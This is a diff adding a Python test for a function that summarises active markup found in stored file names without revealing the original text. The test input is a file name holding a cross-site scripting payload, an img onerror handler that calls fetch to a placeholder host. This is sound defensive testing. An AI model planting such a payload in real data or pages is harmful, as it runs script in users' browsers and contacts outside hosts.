@@ -15,3 +15,10 @@ def test_detecta_contenido_manipulado():
     })
     assert s == {"id anómalo", "nombre_archivo con caracteres de marcado", "letra de opción anómala", "imagen que no es de la web",
                  "texto con marcado activo en preguntas"}
+
+
+def test_describir_marcado_resume_sin_mostrar_el_texto():
+    from revisar_datos_guardados import describir_marcado
+    d = describir_marcado("Apuntes de Ana <img src=x onerror=\"fetch('https://otro.example/a')\">.pdf")
+    assert d["etiquetas"] == ["img"] and d["eventos"] == ["onerror"] and d["funciones"] == ["fetch"] and d["dominios"] == ["otro.example"]
+    assert "Ana" not in str(d)
